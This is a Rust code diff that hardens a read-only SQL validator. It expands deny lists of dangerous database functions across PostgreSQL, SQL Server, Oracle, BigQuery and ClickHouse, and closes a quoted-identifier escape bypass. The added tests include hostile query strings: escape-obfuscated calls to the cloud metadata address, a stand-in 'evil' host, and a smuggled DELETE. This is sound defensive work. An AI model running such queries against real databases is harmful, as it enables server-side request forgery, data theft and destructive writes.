@@ -719,6 +719,35 @@ pub const FORBIDDEN_SQL_FUNCTIONS_ALWAYS: &[&str] = &[
     "pg_cancel_backend",
     "pg_reload_conf",
     "pg_rotate_logfile",
+    "pg_promote",
+    "pg_switch_wal",
+    "pg_create_restore_point",
+    "pg_backup_start",
+    "pg_backup_stop",
+    "pg_create_physical_replication_slot",
+    "pg_create_logical_replication_slot",
+    "pg_drop_replication_slot",
+    "pg_copy_physical_replication_slot",
+    "pg_copy_logical_replication_slot",
+    "pg_logical_slot_get_changes",
+    "pg_logical_slot_get_binary_changes",
+    "pg_replication_slot_advance",
+    "pg_advisory_lock",
+    "pg_advisory_lock_shared",
+    "pg_try_advisory_lock",
+    "pg_try_advisory_lock_shared",
+    "pg_advisory_unlock",
+    "pg_advisory_unlock_shared",
+    "pg_advisory_unlock_all",
+    "pg_log_backend_memory_contexts",
+    "pg_stat_reset",
+    "pg_stat_reset_shared",
+    "pg_stat_reset_single_table_counters",
+    "pg_stat_reset_single_function_counters",
+    "pg_stat_reset_slru",
+    "pg_stat_reset_replication_slot",
+    "pg_stat_reset_subscription_stats",
+    "pg_notify",
     "set_config",
     "query_to_xml",
     "query_to_xmlschema",
@@ -740,6 +769,7 @@ pub const FORBIDDEN_SQL_FUNCTIONS_ALWAYS: &[&str] = &[
     "load_file",
     // SQL Server filesystem & UNC/SMB coercion TVFs
     "fn_get_audit_file",
+    "fn_get_audit_file_v2",
     "dm_os_file_exists",
     "dm_os_enumerate_filesystem",
     "fn_xe_file_target_read_file",
@@ -748,15 +778,20 @@ pub const FORBIDDEN_SQL_FUNCTIONS_ALWAYS: &[&str] = &[
     // Oracle outbound network, filesystem, and dynamic-SQL packages/types
     "utl_http",
     "httpuritype",
+    "urifactory",
+    "apex_web_service",
     "utl_inaddr",
     "utl_tcp",
     "utl_smtp",
     "utl_file",
     "dbms_ldap",
     "dbms_xmlgen",
+    "dbms_xmlquery",
     "dbms_sql",
+    "drithsx",
     "xmltype",
-    // Databricks
+    // BigQuery & Databricks external-query / host-file functions
+    "external_query",
     "http_request",
     "read_files",
 ];
@@ -774,6 +809,7 @@ pub const CLICKHOUSE_FORBIDDEN_CALLS: &[&str] = &[
     "s3cluster",
     "s3queue",
     "gcs",
+    "gcscluster",
     "hdfs",
     "hdfscluster",
     "azureblobstorage",
@@ -1260,9 +1296,10 @@ fn scan_sql_for_dialect(
                 return Err(OPEN_END_REFUSAL.to_string());
             };
             // ClickHouse and BigQuery interpret backslash escapes (such as `\x75`, `\u0075`,
-            // or `\``) inside backtick-quoted identifiers; refuse any backslash inside backticks
-            // on those dialects so identifiers cannot desynchronize or smuggle forbidden calls.
-            if ch == '`'
+            // or `\``) inside BOTH double-quoted and backtick-quoted identifiers; refuse any
+            // backslash inside quoted identifiers on those dialects so identifiers cannot
+            // desynchronize or smuggle forbidden calls.
+            if matches!(ch, '`' | '"')
                 && matches!(
                     dialect,
                     SqlReadOnlyDialect::ClickHouse | SqlReadOnlyDialect::Generic
@@ -2662,6 +2699,34 @@ mod tests {
             (
                 "SELECT * FROM read_files('/mnt/secrets')",
                 SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM \"\\x75rl\"('http://169.254.169.254/', RawBLOB)",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT * FROM \"\\u0075rl\"('http://169.254.169.254/', RawBLOB)",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM gcsCluster('c', 'https://storage.googleapis.com/b/f')",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT SYS.URIFACTORY.GETURI('http://169.254.169.254/').GETCLOB() FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            (
+                "SELECT * FROM sys.fn_get_audit_file_v2('https://evil/', DEFAULT, DEFAULT, DEFAULT, DEFAULT)",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT * FROM EXTERNAL_QUERY('conn', 'DELETE FROM t')",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT pg_advisory_lock(1)",
+                SqlReadOnlyDialect::Postgres,
             ),
         ] {
             assert!(
